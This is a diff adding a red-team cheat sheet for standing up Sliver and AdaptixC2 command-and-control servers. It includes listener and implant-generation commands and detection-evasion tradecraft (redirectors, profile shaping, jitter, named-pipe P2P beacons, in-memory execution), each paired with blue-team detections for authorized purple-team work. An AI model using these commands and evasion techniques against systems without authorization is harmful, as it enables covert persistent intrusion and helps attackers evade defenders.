@@ -1,0 +1,124 @@
+c2 — C2 quick-start pack field reference
+========================================
+The altitude above the C2 commands: which channel to reach for, how to stand a
+team server up fast (`c2up`/`c2down`), and the OPSEC each listener owes the blue
+team. Covers Sliver and AdaptixC2. Companion to ~/hacktheplanet (per-service
+syntax), ~/evasion (getting the implant past AV/EDR) and ~/ippsec (the method).
+The structured, paired-detection view of these attacks is ~/companion (`htpx`),
+canonical for the «ids» below; the blue mirror — what each channel trips in
+Splunk/Sentinel and the Windows event IDs — is PURPLE-TEAM.md.
+
+Folds in vim/neovim (modeline at the bottom wires it): `c2` to open, `za` toggle
+a fold, `zM` close all, `zR` open all. (`c2` opens read-only by design — see
+~/hacktheplanet's header; use `c2 -w` for deliberate editing of the reference.)
+
+SCOPE FIRST. A C2 channel is the loudest, most durable thing you plant on a
+network, and a listener left running is a live ingress. Every listener here is for
+AUTHORIZED red-team engagements with written ROE. `c2up` writes the server and its
+loot into the active engagement ($ENGAGEMENT) and REFUSES to run inside a git repo,
+so artifacts never land in a checkout; tear it DOWN (`c2down`) at the end of every
+session. `<LHOST>`, `<DOMAIN>`, `<PIPE_NAME>`,
+`<TEAMSERVER_PASSWORD>` are the fill slots; nothing is substituted into this file.
+
+
+The pack — c2up / c2down, and where things live
+++++++++++++++++++++++++++++++++++++++++
+# One verb to stand a team server up in the active engagement, logged, with a PID file.
+c2up                 # start whichever team server is installed (sliver preferred)
+c2up sliver          # Sliver:   sliver-server daemon   → $ENGAGEMENT/c2/sliver/
+c2up adaptix         # AdaptixC2: adaptixserver -profile → $ENGAGEMENT/c2/adaptix/
+c2down               # stop every C2 team server this engagement started
+c2down adaptix       # stop just one
+# On first use c2up SEEDS the listener profiles from this repo's templates/c2/ into
+# $ENGAGEMENT/c2/<fw>/ — edit those copies (fill the <SLOTS>), never the repo originals.
+#   $ENGAGEMENT/c2/<fw>/teamserver.pid   the PID c2down kills
+#   $ENGAGEMENT/c2/<fw>/teamserver-*.log the server's stdout/stderr
+# c2up prints your callback host (via `lhost` — the tun/VPN IP a target reaches you on).
+# It is NOT scope-guarded: a listener binds an interface, it has no target to check.
+////////////////////////////////////////
+
+
+Sliver — the quick-start
+++++++++++++++++++++++++++++++++++++++++
+# `c2up sliver` runs the headless team server; connect the operator console with `sliver`
+# (alias → sliver-client), then load $ENGAGEMENT/c2/sliver/sliver-listeners.sliver:
+https --lhost 0.0.0.0 --lport 443                 # HTTPS listener (front with a redirector)
+mtls  --lhost 0.0.0.0 --lport 8888                # mTLS — interactive, per-implant certs
+profiles new beacon --http <LHOST> --seconds 3600 --jitter 1800 --os windows --arch amd64 engage-https
+profiles generate --save ./implant.exe engage-https
+# Channels: mtls (interactive, «mtls-c2-sliver»), https/http beacon («https-beacon-sliver»),
+# dns, wg. Beacon = low-and-slow check-ins; session = interactive. Stage implants off-host.
+# OPSEC tells to own BEFORE you fire:
+#   - self-signed TLS + a stock Go ClientHello → a JA3/cert fingerprint («mtls-c2-ja3»).
+#     Load a real cert; front with uTLS where the build supports it.
+#   - the beacon's inter-arrival distribution survives sleep+jitter («https-beacon-jitter»).
+#   - a long callback domain's age/category is the rare-stack tell a profile can't hide.
+////////////////////////////////////////
+
+
+AdaptixC2 — the quick-start
+++++++++++++++++++++++++++++++++++++++++
+# Open-source (2024+), BOF-centric post-ex. Not in Kali apt — build it:
+#   git clone https://github.com/Adaptix-Framework/AdaptixC2 && cd AdaptixC2 && make
+#   (adaptixserver = team server; AdaptixClient = Qt operator GUI)
+# `c2up adaptix` runs: adaptixserver -profile adaptix-profile.json  (generate server.rsa.* first).
+# Three beacon channels — pick by where the host sits:
+#   BeaconHTTP  egress host, blends with web traffic    → adaptix-listener-http.json
+#   BeaconSMB   EGRESS-LESS host, P2P over a named pipe  → adaptix-listener-smb.json  ★
+#   BeaconTCP   P2P over a raw socket (pivot)
+# The SMB beacon is the one that earns its keep: a locked-down internal host with no
+# outbound gets C2 by LINKING through a peer that does — `link <host> <pipe>` from the
+# parent — so there is no outbound session on the child to hunt. It pays for it by
+# CREATING the pipe (Sysmon 17/18) and talking workstation-to-workstation 445: that pair
+# is «smb-beacon-namedpipe», the detection the purple-loop proves end to end.
+# HTTP beacon: an UNSHAPED listener answers with AdaptixC2's default fingerprint
+# («http-c2-default-profile», «adaptix-http-beacon») — shape uri/headers/UA in the profile.
+# BOF execution runs COFF object files IN the agent (no new process, no disk write) — the
+# evasion win, and the detection gap; see ~/evasion for the in-memory-execution angle.
+////////////////////////////////////////
+
+
+Listener-profile OPSEC — the shared rules
+++++++++++++++++++++++++++++++++++++++++
+# These hold whatever the framework:
+#   - REDIRECTOR, always. The implant's callback host is a redirector (an nginx/CDN/
+#     domain-fronted hop), never the team server's real IP. Burn the redirector, keep the
+#     server. The profiles ship a callback_host separate from host_bind for exactly this.
+#   - SHAPE the profile. Default URIs/headers/User-Agent are the highest-fidelity blue
+#     catch there is (and the first thing to die the moment you load a profile). Mimic the
+#     target's real traffic — a CDN, an analytics beacon, an internal app.
+#   - SLEEP + JITTER. Long sleep, high jitter (±30%+) breaks fixed-interval beacon hunting.
+#     It does NOT break the inter-arrival DISTRIBUTION or the destination's rareness.
+#   - EGRESS-LESS → go P2P. No outbound? SMB/TCP beacon linked through a peer. You trade an
+#     outbound session (easy to see) for a named pipe + internal 445 (needs host telemetry).
+#   - mTLS hides the payload, not the handshake: a client cert outbound to a non-PKI
+#     destination is rare on its own, no fingerprint list required.
+////////////////////////////////////////
+
+
+What it trips — the blue mirror
+++++++++++++++++++++++++++++++++++++++++
+# Every channel above has a paired detection; this is where to read it from the defender's
+# side (PURPLE-TEAM.md has the Splunk/Sentinel queries + event IDs, ~/companion the pairs):
+#   HTTPS beacon        «https-beacon-sliver»     → «https-beacon-jitter»  (inter-arrival CV)
+#   mTLS session        «mtls-c2-sliver»          → «mtls-c2-ja3»          (client-cert + JA4/JA3)
+#   AdaptixC2 HTTP      «adaptix-http-beacon»     → «http-c2-default-profile» (default artifacts + rare dest)
+#   AdaptixC2 SMB P2P   «adaptix-smb-beacon»      → «smb-beacon-namedpipe» (Sysmon 17/18 + peer 445) ★ proven
+#   reverse tunnel      «reverse-tunnel-chisel»   → «reverse-tunnel-detect»
+# Running the purple loop (in dotfiles-Defense): `make purple-loop` joins each attack to
+# its detection and whether the rule actually FIRES on a replay fixture. smb-beacon-namedpipe
+# closes end-to-end there — the gap between "we have a rule" and "the rule works".
+////////////////////////////////////////
+
+
+Pick the channel — condensed
+++++++++++++++++++++++++++++++++++++++++
+# Egress host, want quiet beaconing   → HTTPS/HTTP beacon, shaped profile, long sleep+jitter
+# Egress host, want interactive       → mTLS (Sliver) / BeaconHTTP interactive (AdaptixC2)
+# EGRESS-LESS internal host           → SMB named-pipe beacon, link through a peer  ★
+# Pivot a whole subnet                → reverse tunnel (chisel/ligolo), or TCP beacon P2P
+# In-memory post-ex, minimal footprint→ AdaptixC2 BOFs (COFF in-process) — see ~/evasion
+# Rule of the pack: stand it up in the engagement (`c2up`), front it with a redirector,
+# shape the profile, and TEAR IT DOWN (`c2down`) when you stop. Report as you go (`note`).
+
+# vim: set fdm=marker fmr=++++++++++++++++++++++++++++++++++++++++,//////////////////////////////////////// fdl=0 :
